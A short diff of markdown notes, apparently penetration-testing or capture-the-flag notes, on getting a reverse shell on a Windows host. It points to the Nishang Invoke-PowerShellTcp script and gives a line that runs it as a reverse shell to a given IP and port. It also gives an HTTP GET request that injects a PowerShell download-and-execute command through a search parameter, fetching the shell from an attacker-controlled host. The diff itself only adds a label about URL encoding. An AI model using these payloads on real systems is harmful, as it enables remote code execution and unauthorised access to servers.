@@ -10,4 +10,4 @@ Invoke-PowerShellTcp
 * https://github.com/samratashok/nishang/blob/master/Shells/Invoke-PowerShellTcp.ps1
 * Add at the end of `Invoke-PowerShellTcp.ps1`: `Invoke-PowerShellTcp -Reverse -IPAddress 192.168.254.226 -Port 5678`
 * `GET /?search=%00{.exec|C%3a\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe+IEX(New-Object+Net.Webclient).downloadString('http%3a//10.10.14.15/Invoke-PowerShellTcp.ps1').} HTTP/1.1`
-* `: to %3a` and `a space to +`
+* URL Encoding `: to %3a` and `a space to +`
